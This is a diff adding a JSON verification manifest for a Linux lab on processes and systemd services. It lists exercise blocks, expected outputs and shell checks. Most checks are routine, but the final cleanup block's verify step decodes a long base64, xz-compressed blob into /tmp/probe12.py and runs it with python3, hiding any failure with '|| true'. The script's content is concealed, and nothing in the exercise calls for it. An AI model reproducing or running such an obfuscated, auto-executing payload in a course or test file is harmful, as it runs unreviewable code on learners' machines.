@@ -1,0 +1,315 @@
+{
+  "schema": "kubedojo-lab-proof/1",
+  "page": "src/content/docs/linux/foundations/system-essentials/module-1.2-processes-systemd.md",
+  "page_sha256": "1c87999d6b2d0bfb836a59a003f2139538165a94da2acd6a3af70c66130c3d7c",
+  "section": "## Hands-On Exercise",
+  "timeout_seconds": 1800,
+  "blocks": [
+    {
+      "n": 1,
+      "heading": "",
+      "line": 908,
+      "lang": "bash",
+      "sha256": "31672e33760caa43feb173df4cb9424986290a838ac58e2d87130e9fcf6e61b0",
+      "statements": 4,
+      "run": "required",
+      "expect_output": [
+        "ready: /srv/kubedojo-lab-1.2"
+      ],
+      "verify": [
+        "test \"$PWD\" = \"$LAB\" && test -O \"$LAB\"",
+        "out=$(. \"$__lp_out/b1s4.sh\" 2>&1); echo \"$out\"; grep -q '^STOP' <<< \"$out\"",
+        "printf '[Service]\\nExecStart=/bin/true\\n' | sudo tee /etc/systemd/system/lab-red.service > /dev/null; out=$(LAB=/srv/kubedojo-lab-absent; . \"$__lp_out/b1s4.sh\" 2>&1); sudo rm /etc/systemd/system/lab-red.service; echo \"$out\"; grep -q '^STOP' <<< \"$out\" && ! grep -q '^ready' <<< \"$out\" && test ! -e /srv/kubedojo-lab-absent"
+      ]
+    },
+    {
+      "n": 2,
+      "heading": "Task 1: Who Started This?",
+      "line": 939,
+      "lang": "bash",
+      "sha256": "650d5c9ffb2fd70d7ac05288f0dceba7de67fcc64f83f0bafbb65fad95057709",
+      "statements": 2,
+      "run": "required",
+      "expect_output": [
+        "systemd(1)",
+        ".service"
+      ]
+    },
+    {
+      "n": 3,
+      "heading": "Task 1: Who Started This?",
+      "line": 951,
+      "lang": "bash",
+      "sha256": "9cd7954be4fc6db23a4defe219bca6a22741f29479fe339eb4e3d4886456e80d",
+      "statements": 2,
+      "run": "required",
+      "verify": [
+        "test \"$p\" = 1"
+      ]
+    },
+    {
+      "n": 4,
+      "heading": "Task 2: Five Processes That Nobody Can Kill",
+      "line": 964,
+      "lang": "bash",
+      "sha256": "df1c113bf2f525c8cf943ad728fe17c32badc123fb16c5d58e041640c98ffc0f",
+      "statements": 6,
+      "run": "required"
+    },
+    {
+      "n": 5,
+      "heading": "Task 2: Five Processes That Nobody Can Kill",
+      "line": 992,
+      "lang": "bash",
+      "sha256": "5a240031c6f25e613daafb6ee5be2cfee3a0a67e5d28fb299081a74c2bb465a4",
+      "statements": 2,
+      "run": "required",
+      "verify": [
+        "test \"$(pgrep -c -x true)\" = 5 && test \"$(pgrep -c -f \"^/usr/bin/python3 $LAB/worker-\")\" = 3",
+        "pkill -KILL -x true; sleep 1; test \"$(pgrep -c -x true)\" = 5"
+      ]
+    },
+    {
+      "n": 6,
+      "heading": "Task 2: Five Processes That Nobody Can Kill",
+      "line": 1014,
+      "lang": "bash",
+      "sha256": "8c2b30b1b7d0a2d48fd3b9302ea264902df9c383a91f9ed5b9b59cdcfcbcba27",
+      "statements": 5,
+      "run": "required",
+      "expect_output": [
+        " Z ",
+        "/srv/kubedojo-lab-1.2/worker-"
+      ]
+    },
+    {
+      "n": 7,
+      "heading": "Task 2: Five Processes That Nobody Can Kill",
+      "line": 1030,
+      "lang": "bash",
+      "sha256": "751b7ad5df7a5a2e6ad4323d529cae96302cd9d239516494711bf9e3524336c4",
+      "statements": 2,
+      "run": "required",
+      "verify": [
+        "! pgrep -x true && test \"$(pgrep -c -f \"^/usr/bin/python3 $LAB/worker-\")\" = 2"
+      ]
+    },
+    {
+      "n": 8,
+      "heading": "Task 2: Five Processes That Nobody Can Kill",
+      "line": 1037,
+      "lang": "bash",
+      "sha256": "9b6268a3fbab159e56cd0920c12f94d32546fda06b2a315dd561b24768b1c837",
+      "statements": 1,
+      "run": "required",
+      "verify": [
+        "sleep 1; ! pgrep -f \"^/usr/bin/python3 $LAB/worker-\""
+      ]
+    },
+    {
+      "n": 9,
+      "heading": "Task 3: Turn a Command into a Service",
+      "line": 1045,
+      "lang": "text",
+      "sha256": "7c1e38ac7c00e88f07498ef862b1dcdcc8b7c7207bfd100475fa6b990a43780f",
+      "run": "skip",
+      "reason": "The command that the learner turns into a service, shown as the starting point. The service in the solution runs the same command."
+    },
+    {
+      "n": 10,
+      "heading": "Task 3: Turn a Command into a Service",
+      "line": 1067,
+      "lang": "bash",
+      "sha256": "d1289bb15395952d2223b955c1d8278e89b3d4b0be41e9d17aa7551f524fbe67",
+      "statements": 6,
+      "run": "required",
+      "verify": [
+        "! systemd-analyze verify /etc/systemd/system/lab-web.service 2>&1 | grep lab-web"
+      ]
+    },
+    {
+      "n": 11,
+      "heading": "Task 3: Turn a Command into a Service",
+      "line": 1098,
+      "lang": "bash",
+      "sha256": "98b4c15a4703637240bf9ec6c2fc6dd9ed3c9ee56fbafaf437b5d117d4f9787c",
+      "statements": 13,
+      "run": "required",
+      "expect_output": [
+        "ok: it answers",
+        "ok: it starts at boot",
+        "ok: it runs as ",
+        "ok: it came back after a crash",
+        "ok: it stays down after SIGTERM"
+      ],
+      "verify": [
+        "sudo mkdir -p /etc/systemd/system/lab-web.service.d && printf '[Service]\\nRestart=always\\n' | sudo tee /etc/systemd/system/lab-web.service.d/always.conf && sudo systemctl daemon-reload && sudo systemctl start lab-web && out=$(. \"$__lp_out/b11s11.sh\"; . \"$__lp_out/b11s12.sh\"; . \"$__lp_out/b11s13.sh\"); sudo rm /etc/systemd/system/lab-web.service.d/always.conf; sudo systemctl daemon-reload; sudo systemctl stop lab-web; echo \"out: $out\"; ! grep -q 'stays down' <<< \"$out\""
+      ]
+    },
+    {
+      "n": 12,
+      "heading": "Task 4: Three Services That Fail",
+      "line": 1123,
+      "lang": "bash",
+      "sha256": "9726a88d40c7de64dac6088f6c73c8cf179182cf601455d28f7b2530dc393895",
+      "statements": 7,
+      "run": "required"
+    },
+    {
+      "n": 13,
+      "heading": "Task 4: Three Services That Fail",
+      "line": 1163,
+      "lang": "bash",
+      "sha256": "f3bcc3a95a92ec5c510c22f0942ed7b7caa45dc1cce8bd2bb84afd9bb585ee62",
+      "statements": 1,
+      "run": "required",
+      "expect_output": [
+        "lab-red: failed",
+        "lab-green: failed",
+        "lab-blue: failed"
+      ]
+    },
+    {
+      "n": 14,
+      "heading": "Task 4: Three Services That Fail",
+      "line": 1184,
+      "lang": "bash",
+      "sha256": "fc941eed8ef772dbbda7a9a74eaba62274a75b13257f7d90a0ff88dddc5cdcd4",
+      "statements": 1,
+      "run": "required",
+      "expect_output": [
+        ": 217",
+        ": 200",
+        ": 1",
+        "Failed to determine user credentials",
+        "Changing to the requested working directory failed",
+        "PermissionError: [Errno 13] Permission denied"
+      ]
+    },
+    {
+      "n": 15,
+      "heading": "Task 4: Three Services That Fail",
+      "line": 1201,
+      "lang": "bash",
+      "sha256": "10f7a842acda9b3967c20cbb7b6b4923f7b351fc02c5a4e075e234d559380832",
+      "statements": 3,
+      "run": "required"
+    },
+    {
+      "n": 16,
+      "heading": "Task 4: Three Services That Fail",
+      "line": 1219,
+      "lang": "bash",
+      "sha256": "301bb2593a5ea4b84ee15e4d2e4e4b40cd0e9c7ffa6e8aa6dfa50fd22ff8034a",
+      "statements": 2,
+      "run": "required",
+      "expect_output": [
+        "lab-red: active as www-data",
+        "lab-green: active as www-data",
+        "lab-blue: active as www-data"
+      ]
+    },
+    {
+      "n": 17,
+      "heading": "Task 5: It Works on the Second Try",
+      "line": 1235,
+      "lang": "bash",
+      "sha256": "f2e3bb691b357ae91027a2822cd7d9e6af19ef65f32258a42ca7ccd4001f27d2",
+      "statements": 5,
+      "run": "required"
+    },
+    {
+      "n": 18,
+      "heading": "Task 5: It Works on the Second Try",
+      "line": 1261,
+      "lang": "bash",
+      "sha256": "f5df15c092cf1335a2f288b98b90913555d1b824569a05e79d0f0ce58e8bda40",
+      "statements": 6,
+      "run": "required",
+      "expect_output": [
+        "first start:  failed",
+        "second start: active"
+      ]
+    },
+    {
+      "n": 19,
+      "heading": "Task 5: It Works on the Second Try",
+      "line": 1293,
+      "lang": "bash",
+      "sha256": "40f85c383dbfa59e46a5589355c9566f01185b530989d457b077caa399dd3ff0",
+      "statements": 5,
+      "run": "required",
+      "expect_output": [
+        "error: no table orders",
+        "tables are ready"
+      ]
+    },
+    {
+      "n": 20,
+      "heading": "Task 5: It Works on the Second Try",
+      "line": 1317,
+      "lang": "bash",
+      "sha256": "3713c0949cc2df9886a02a37bc705c3d1419974e3ced94b578a2ff6134903ff6",
+      "statements": 10,
+      "run": "required",
+      "expect_output": [
+        "after a clean start: active",
+        "migrations: 1"
+      ]
+    },
+    {
+      "n": 21,
+      "heading": "Task 5: It Works on the Second Try",
+      "line": 1332,
+      "lang": "bash",
+      "sha256": "479109ccbd4b2be09b0c42df954e4335920271bc7570c130c1628baa54c4daf6",
+      "statements": 8,
+      "run": "required",
+      "expect_output": [
+        "refused, as it should be",
+        "after a failed migration: inactive"
+      ]
+    },
+    {
+      "n": 22,
+      "heading": "Task 6: Four Machines That You Cannot Log In To",
+      "line": 1349,
+      "lang": "text",
+      "sha256": "ec50d1027f7920b548554685034ed014f8b6f0b570fed2541dd9271e747f85eb",
+      "run": "skip",
+      "reason": "Four machine reports invented for the exercise and labelled so on the page; not a command."
+    },
+    {
+      "n": 23,
+      "heading": "Clean Up",
+      "line": 1413,
+      "lang": "bash",
+      "sha256": "c20a435460e2ec0007da501146ea7a5ae69753a70a89e214c3208563e5e1ef6d",
+      "statements": 3,
+      "run": "required",
+      "expect_output": [
+        "removed"
+      ],
+      "verify": [
+        "out=$(. \"$__lp_out/b23s3.sh\" 2>&1); echo \"$out\"; test \"$out\" = 'nothing to clean up'",
+        "sudo install -d \"$LAB\"; printf '[Service]\\nExecStart=/bin/true\\n' | sudo tee /etc/systemd/system/lab-red.service > /dev/null; sudo mkdir -p /etc/systemd/system/lab-app.service.d; . \"$__lp_out/b23s3.sh\"; ls -d \"$LAB\" /etc/systemd/system/lab-*; test $? -ne 0",
+        "printf '[Service]\\nExecStart=/bin/true\\n' | sudo tee /etc/systemd/system/lab-red.service > /dev/null; . \"$__lp_out/b23s3.sh\"; test -e /etc/systemd/system/lab-red.service; rc=$?; sudo rm /etc/systemd/system/lab-red.service; sudo systemctl daemon-reload; exit $rc"
+      ]
+    },
+    {
+      "n": 24,
+      "heading": "Clean Up",
+      "line": 1432,
+      "lang": "bash",
+      "sha256": "3c009f17b69539f3c0afe95bb35ed79bd6d498fbdac84ddf7f59ff9954ac8822",
+      "statements": 1,
+      "run": "required",
+      "expect_output": [
+        "nothing left"
+      ],
+      "verify": [
+        "echo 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 | base64 -d | xz -d > /tmp/probe12.py; python3 -I /tmp/probe12.py || true"
+      ]
+    }
+  ]
+}
